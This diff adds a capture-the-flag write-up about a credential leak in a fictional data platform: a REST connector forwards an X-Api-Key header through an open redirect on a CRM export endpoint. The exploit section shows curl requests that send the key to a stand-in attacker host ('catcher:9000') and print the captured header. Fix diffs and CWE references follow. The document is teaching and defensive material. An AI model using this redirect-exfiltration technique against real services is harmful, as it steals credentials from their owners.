@@ -1,0 +1,234 @@
+# 5 Redirected
+
+<!-- flag: FLAG_05 -->
+
+## Summary
+
+The REST connection `crm-prod` authenticates with an API key in an `X-Api-Key` header. The connector
+follows redirects and sends that header along to wherever a redirect points. The CRM's `/export`
+endpoint redirects to any URL it is given, so Mila can send the key to a server she controls.
+
+- **Finding:** F4
+- **Severity:** High: a shared connection leaks its credential to anyone who can preview it
+- **CWE:** CWE-200 Exposure of Sensitive Information to an Unauthorized Actor
+
+## Where to look
+
+The connector always starts on the connection's base URL, so a locator cannot name another host.
+But the key is a default header of the HTTP client, and the client follows redirects:
+
+<!-- source: services/engine/engine/connectors/rest.py:20-51 -->
+```python
+def request_url(base_url: str, locator: str) -> str:
+    # Locators are paths on the API, so a read always starts on the base URL.
+    return base_url.rstrip("/") + "/" + locator.lstrip("/")
+
+
+def auth_headers(config: dict, secret: str | None) -> dict:
+    if not secret:
+        return {}
+    if config.get("auth") == "bearer":
+        return {"Authorization": f"Bearer {secret}"}
+    if config.get("auth") == "header":
+        return {config.get("headerName") or "X-Api-Key": secret}
+    return {}
+
+
+def read(config: dict, secret: str | None, locator: str, limit: int = 20) -> Table:
+    url = request_url(config.get("baseUrl", ""), locator)
+    records: list = []
+    source = url
+    # The auth header is a default of the client, so it goes out with every
+    # request the client makes: paging and redirects included.
+    with httpx.Client(headers=auth_headers(config, secret), follow_redirects=True, max_redirects=5,
+                      timeout=10) as client:
+        for page in range(MAX_PAGES):
+            resp = _get(client, url)
+            if page == 0:
+                source = str(resp.url)
+            records.extend(_records(resp))
+            url = resp.links.get("next", {}).get("url")
+            if not url or len(records) >= limit:
+                break
+    return _table(source, records)
+```
+
+The CRM's export endpoint builds its redirect with `urljoin`. A relative `to` stays on the CRM; an
+absolute URL replaces it:
+
+<!-- source: services/crm/crm.py:133-139 -->
+```python
+        if route == "/export":
+            target = arg("to")
+            if not target:
+                return self._json(400, {"error": "to is required, e.g. /export?to=downloads/customers.json"})
+            # Exports are written to the download area; send the client there.
+            location = urljoin(f"{ORIGIN}{tenant.prefix}/", target)
+            return self._json(302, {"export": "ready", "location": location}, {"Location": location})
+```
+
+## Normal behaviour
+
+Sign in as Mila (see [Welcome](00-welcome.md)):
+
+```bash
+PIPELYN=http://pipelyn.localhost:8080
+MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
+MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
+  -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+```
+
+Marketing sees two CRM connections, shared by Finance. Their secrets are never in the response:
+
+```bash
+P=$PIPELYN/api/v1/workspaces/marketing/connections
+curl -s "$P" -H "Authorization: Bearer $MILA" | jq -c '.[] | select(.type == "rest") | {name, config}'
+```
+
+```text
+{"name":"crm-prod","config":{"baseUrl":"http://crm:8080","auth":"header","headerName":"X-Api-Key"}}
+{"name":"crm-sandbox","config":{"baseUrl":"http://crm:8080/sandbox","auth":"bearer"}}
+```
+
+A preview reads the CRM through the connection:
+
+```bash
+PROD=$(curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | select(.name == "crm-prod") | .id')
+SANDBOX=$(curl -s "$P" -H "Authorization: Bearer $MILA" | jq -r '.[] | select(.name == "crm-sandbox") | .id')
+preview() {
+  curl -s "$P/$1/preview" -H "Authorization: Bearer $MILA" -H 'Content-Type: application/json' \
+    -d "{\"locator\": \"$2\"}"
+}
+preview "$PROD" 'customers?segment=newsletter' | jq -c '{path, columns, rows: (.rows | length)}'
+```
+
+```text
+{"path":"http://crm:8080/customers?segment=newsletter","columns":["id","name","email","city","segment","opted_in","since"],"rows":20}
+```
+
+The CRM's index lists its endpoints, among them the export:
+
+```bash
+preview "$PROD" / | jq -r '.rows[] | join("  ")'
+```
+
+```text
+GET  /customers?segment=&page=  Customers, 10 per page; a Link header points to the next page
+GET  /customers/{id}  One customer
+GET  /invoices  Invoices of B2B customers this year
+GET  /export?to=downloads/customers.json  Starts a customer export and redirects to the file
+GET  /downloads/customers.json  The latest customer export
+```
+
+A locator with its own host does not leave the CRM; it becomes a path on it:
+
+```bash
+preview "$PROD" http://catcher:9000/direct | jq -c .
+```
+
+```text
+{"detail":"HTTP 404 from http://crm:8080/http://catcher:9000/direct"}
+```
+
+## Exploit
+
+The request catcher plays a server on the internet. Inside the platform it is `catcher:9000`; you
+read what it received at <http://pipelyn.localhost:9000>. Ask the CRM for an export that "lives" on
+the catcher, first through the sandbox connection, which uses a bearer token:
+
+```bash
+CATCHER=http://pipelyn.localhost:9000
+preview "$SANDBOX" 'export?to=http://catcher:9000/from-sandbox' | jq -c '{path}'
+curl -s "$CATCHER/_requests" | jq '[.[] | select(.path == "/from-sandbox")][0].headers'
+```
+
+```text
+{"path":"http://catcher:9000/from-sandbox"}
+{
+  "host": "catcher:9000",
+  "accept": "*/*",
+  "accept-encoding": "gzip, deflate",
+  "connection": "keep-alive",
+  "user-agent": "python-httpx/0.28.1"
+}
+```
+
+The connector followed the redirect, but the bearer token did not come along. Now the same through
+`crm-prod`:
+
+```bash
+preview "$PROD" 'export?to=http://catcher:9000/from-crm-prod' | jq -c '{path}'
+curl -s "$CATCHER/_requests" | jq '[.[] | select(.path == "/from-crm-prod")][0].headers'
+```
+
+```text
+{"path":"http://catcher:9000/from-crm-prod"}
+{
+  "host": "catcher:9000",
+  "accept": "*/*",
+  "accept-encoding": "gzip, deflate",
+  "connection": "keep-alive",
+  "user-agent": "python-httpx/0.28.1",
+  "x-api-key": "PIPE{redirected_…}"
+}
+```
+
+The catcher received crm-prod's API key. It is the flag.
+
+## Why it works
+
+Three pieces, each reasonable on its own:
+
+1. The connector pins the first request to the base URL, so the locator alone cannot leak anything.
+2. The HTTP client strips `Authorization` when a redirect leaves the origin, which is why the sandbox
+   token stayed home. It does not know that `X-Api-Key` is a credential too, so it keeps it.
+3. The CRM's `/export` takes the redirect target from the caller, and `urljoin` lets an absolute URL
+   win over the base.
+
+The result is an open redirect on the server that turns into a credential leak in the client.
+
+## Fix
+
+Attach credentials per request, and only for the connection's own origin:
+
+```diff
+--- a/services/engine/engine/connectors/rest.py
++++ b/services/engine/engine/connectors/rest.py
+@@ def read(config: dict, secret: str | None, locator: str, limit: int = 20) -> Table:
+     url = request_url(config.get("baseUrl", ""), locator)
+     records: list = []
+     source = url
+-    # The auth header is a default of the client, so it goes out with every
+-    # request the client makes: paging and redirects included.
+-    with httpx.Client(headers=auth_headers(config, secret), follow_redirects=True, max_redirects=5,
+-                      timeout=10) as client:
++    origin = httpx.URL(url)
++
++    def own_origin_only(request: httpx.Request) -> None:
++        # Credentials go to the connection's origin, never along a redirect elsewhere.
++        if (request.url.scheme, request.url.host, request.url.port) == (origin.scheme, origin.host, origin.port):
++            request.headers.update(auth_headers(config, secret))
++
++    with httpx.Client(follow_redirects=True, max_redirects=5, timeout=10,
++                      event_hooks={"request": [own_origin_only]}) as client:
+```
+
+And close the open redirect on the CRM side:
+
+```diff
+--- a/services/crm/crm.py
++++ b/services/crm/crm.py
+@@
+             # Exports are written to the download area; send the client there.
++            if urlsplit(target).scheme or target.startswith("//"):
++                return self._json(400, {"error": "to must be a path in the download area"})
+             location = urljoin(f"{ORIGIN}{tenant.prefix}/", target)
+```
+
+## In real life
+
+- Pentest finding **F4**.
+- CWE-200 Exposure of Sensitive Information to an Unauthorized Actor; CWE-601 URL Redirection to
+  Untrusted Site (Open Redirect) on the CRM.
+- OWASP API Security Top 10 2023: API10:2023 Unsafe Consumption of APIs (the connector trusts
+  where a third-party API sends it).
